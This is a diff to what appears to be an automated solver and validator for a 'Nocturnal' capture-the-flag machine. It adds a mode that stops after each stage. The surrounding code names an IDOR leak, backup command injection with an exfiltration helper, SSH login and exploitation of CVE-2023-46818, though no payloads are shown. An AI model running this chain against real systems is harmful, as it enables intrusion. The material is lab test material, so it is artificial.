@@ -29,6 +29,9 @@ EXPECTED = {
     "user": os.environ["EXPECTED_USER"],
     "root": os.environ["EXPECTED_ROOT"],
 }
+CHALLENGE_MODE = os.environ.get("CHALLENGE_MODE", "root")
+if CHALLENGE_MODE not in {"web_idor", "web_rce", "user", "root"}:
+    raise SystemExit("CHALLENGE_MODE must be web_idor, web_rce, user or root")
 CAPTURE = {}
 EVENTS = {}
 LOCK = threading.Lock()
@@ -178,6 +181,10 @@ def register_and_upload():
         raise RuntimeError("the leaked ODT did not contain the expected credential and Flag")
     if flag_match.group(0) != EXPECTED["web_idor"]:
         raise RuntimeError("the IDOR document returned the wrong versioned Flag")
+    print("PASS: normal registration/upload, username oracle, unauthenticated IDOR and exact Web Flag", flush=True)
+    if CHALLENGE_MODE == "web_idor":
+        print("PASS: Nocturnal File Access focused Challenge completed from a clean instance", flush=True)
+        return None
 
     admin = requests.Session()
     login = admin.post(
@@ -192,7 +199,6 @@ def register_and_upload():
     if "cleanEntry" not in source.text or "backup_" not in source.text:
         raise RuntimeError("the administrator source viewer did not expose the backup implementation")
 
-    print("PASS: normal registration/upload, username oracle, unauthenticated IDOR and exact Web Flag")
     return admin
 
 def command_injection_exfil(admin: requests.Session, remote_path: str, callback_path: str):
@@ -336,6 +342,10 @@ def main():
         ).decode("utf-8", "replace").strip()
         if web_flag != EXPECTED["web_rce"]:
             raise RuntimeError("the www-data command-injection stage returned the wrong Flag")
+        print("PASS: admin source review, backup newline/tab command injection and exact www-data Flag", flush=True)
+        if CHALLENGE_MODE == "web_rce":
+            print("PASS: Nocturnal Backup focused Challenge completed from a clean instance", flush=True)
+            return
 
         env_data = command_injection_exfil(
             admin,
@@ -368,7 +378,10 @@ def main():
         user_output = ssh_run(tobias_password, "cat /home/tobias/user.txt").strip()
         if user_output != EXPECTED["user"]:
             raise RuntimeError("SSH returned the wrong versioned User Flag")
-        print("PASS: newline/tab command injection, www-data Flag, .env/SQLite recovery and SSH User Flag")
+        print("PASS: newline/tab command injection, www-data Flag, .env/SQLite recovery and SSH User Flag", flush=True)
+        if CHALLENGE_MODE == "user":
+            print("PASS: Nocturnal SSH focused Challenge completed from a clean instance", flush=True)
+            return
 
         try:
             with socket.create_connection((TARGET, 8080), timeout=2):
@@ -397,7 +410,8 @@ def main():
                 + " exact_root_flag=" + repr(EXPECTED["root"] in root_output)
             )
         print("PASS: loopback-only ISPConfig through SSH tunnel, real CVE-2023-46818, exact Root Flag as root")
-        print("PASS: all four Nocturnal Flags match the release Manifest")
+        print("PASS: all four Nocturnal Flags match the release Manifest", flush=True)
+        print("PASS: Nocturnal ISPConfig focused Challenge completed from a clean instance", flush=True)
     finally:
         if tunnel is not None:
             tunnel.terminate()
